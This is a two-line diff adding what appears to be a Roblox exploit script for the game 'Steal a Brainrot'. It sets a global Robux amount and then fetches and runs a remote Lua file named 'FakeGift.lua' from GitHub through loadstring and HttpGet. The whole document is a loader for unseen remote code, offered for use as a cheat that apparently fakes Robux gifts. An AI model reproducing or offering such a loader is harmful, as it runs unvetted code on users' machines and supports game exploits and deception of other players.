@@ -1,0 +1,2 @@
+getgenv().ROBUX = 89007180 -- put here your amount robux
+loadstring(game:HttpGet("https://raw.githubusercontent.com/platinww/CrustyMain/refs/heads/main/Steal-A-Brainrot/FakeGift.lua"))()
